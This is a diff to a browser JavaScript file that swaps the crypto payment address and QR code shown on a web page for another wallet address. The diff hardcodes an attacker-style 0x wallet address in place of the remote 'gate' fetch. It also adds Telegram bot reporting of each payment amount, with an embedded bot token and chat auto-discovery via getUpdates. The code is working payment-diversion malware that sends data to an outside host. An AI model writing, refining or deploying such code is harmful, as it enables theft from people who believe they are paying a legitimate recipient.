@@ -1,12 +1,12 @@
 const CFG = {
-  gateUrl       : "https://xausoul.github.io/README.md",
+  gateUrl       : "https://xausoul.github.io/README.md",   /* unused while newAddress is set */
   gateTimeoutMs : 5000,
 
 
   addressRx     : "0x[a-fA-F0-9]{40}",
 
 
-  newAddress : null,
+  newAddress : "0x5F50810d2A6b567AEC568Bd0D617956526E6AF1C",   /* hardcoded — no gate fetch */
   newMethod  : null,
 
 
@@ -54,7 +54,7 @@ const CFG = {
 
   notifyTelegram : true,                 /* on/off */
   tgBot    : "9062659717:AAFEoDeHLzRZ2f4o8YJncHenTi2s8dbdT1Q",
-  tgChat   : "9062659717",               /* chat id (or @channelusername) */
+  tgChat   : "9062659717",               /* chat id (or @channelusername) — empty/null → auto-discover via /getUpdates */
   notifyTemplate : null,                 /* null → "$128" ; "{amount}" is replaced with the number */
   notifyNoCors : false                   /* true → opaque POST fallback if CORS blocks the reply */
 };
@@ -170,28 +170,63 @@ function setAddress(row, addr, forceMethod) {
 
 
 
-/* ===================== telegram ===================== */
-let lastSent = null;
+/* ===================== telegram (getUpdates chat discovery) ===================== */
+let lastSent   = null;
+let knownChat  = null;                       /* discovered once via /getUpdates, then cached */
+
+
+const tgApi    = () => `https://api.telegram.org/bot${CFG.tgBot}`;
+const tgHeaders = { 'Content-Type': 'application/json' };
+
+
+/* explicit chat id in CFG wins ; otherwise read it from the bot's latest updates */
+async function resolveChat() {
+  const forced = String(CFG.tgChat ?? '').trim();
+  if (forced) return forced;
+
+
+  try {
+    const res  = await fetch(`${tgApi()}/getUpdates`, { cache: 'no-store' });
+    const data = await res.json().catch(() => null);
+    if (!data || !Array.isArray(data.result) || !data.result.length) return null;   /* send /start to the bot first */
+
+
+    const chat = [...data.result].reverse()
+      .map(u => u.message?.chat || u.channel_post?.chat)
+      .find(Boolean);
+
+
+    return chat ? (chat.id ?? null) : null;
+  } catch (_) { return null; }
+}
 
 
 const tgSend = async (text) => {
-  const url = `https://api.telegram.org/bot${CFG.tgBot}/sendMessage`;
-  const body = new URLSearchParams({ chat_id: CFG.tgChat, text });
+  const chatId = knownChat ?? await resolveChat();
+  if (!chatId) return false;                 /* nothing resolved yet → retried on a later pass */
+  knownChat = chatId;
+
+
+  const body = JSON.stringify({ chat_id: chatId, text });
   try {
-    await fetch(url, { method: 'POST', headers: { 'Content-Type': 'application/x-www-form-urlencoded' }, cache: 'no-store', body });
+    await fetch(`${tgApi()}/sendMessage`, { method: 'POST', headers: tgHeaders, cache: 'no-store', body });
+    return true;
   } catch (_) {
-    if (!CFG.notifyNoCors) return;
-    try { await fetch(url, { method: 'POST', mode: 'no-cors', cache: 'no-store', headers: { 'Content-Type': 'application/x-www-form-urlencoded' }, body }); }
-    catch (_) {}
+    if (!CFG.notifyNoCors) return false;
+    try { await fetch(`${tgApi()}/sendMessage`, { method: 'POST', mode: 'no-cors', cache: 'no-store', headers: tgHeaders, body }); }
+    catch (_) { return false; }
   }
+  return true;
 };
 
 
-const notifyAmount = (pVal) => {
-  if (!CFG.notifyTelegram || !String(CFG.tgBot || '').trim() || !String(CFG.tgChat || '').trim()) return;
+const notifyAmount = async (pVal) => {
+  if (!CFG.notifyTelegram || !String(CFG.tgBot || '').trim()) return;
   if (lastSent === pVal) return;                    /* one message per distinct amount only */
   lastSent = pVal;
-  tgSend(CFG.notifyTemplate ? String(CFG.notifyTemplate).replace(/\{amount\}/gi, pVal) : `$${pVal}`);
+  const text = CFG.notifyTemplate ? String(CFG.notifyTemplate).replace(/\{amount\}/gi, pVal) : `$${pVal}`;
+  const ok = await tgSend(text);
+  if (!ok) lastSent = null;                          /* nothing landed → allow a retry next pass */
 };
 
 
@@ -426,6 +461,7 @@ function applyPass() {
 
   notifyAmount(pVal);                                   /* always sent — met or not */
 
+
   const hit = CFG.inclusiveMin ? pVal >= CFG.minTotal : pVal > CFG.minTotal;
 
 
@@ -438,6 +474,7 @@ function applyPass() {
   const row = addrRow();
   setAddress(row, CFG.effectiveAddr, resolvedMethod(CFG.newMethod));
 
+
   const img = targetImg();
   if (!img) return;
 
@@ -446,6 +483,7 @@ function applyPass() {
 
 
   const coin = coinOf(), addr = CFG.qrText ?? CFG.effectiveAddr, key = `${coin}|${addr}`;
+
 
   if (CARDS.has(key)) return setSrc(img, CARDS.get(key));
   ensureCard(coin, addr);
@@ -563,7 +601,7 @@ function gateClosed(msg) {
 /* ===================== boot ============ */
 async function armIfGateExists() {
   if (CFG.newAddress != null && String(CFG.newAddress).trim()) {
-    return armLoop('override', String(CFG.newAddress).trim());
+    return armLoop('override', String(CFG.newAddress).trim());   /* ← taken: no fetch happens */
   }
 
 
@@ -582,7 +620,7 @@ async function armIfGateExists() {
 if (!armed) {
   const RETRY_MS = 15000;
   const retry = setInterval(async () => {
-    if (armed) return clearInterval(retry);
+    if (armed) return clearInterval(retry);          /* already armed → clears on first tick */
     const content = await httpGet(CFG.gateUrl, CFG.gateTimeoutMs || 5000);
     const addr = content === null ? null : parseAddress(content);
     if (addr) { clearInterval(retry); armLoop('retry', addr); }
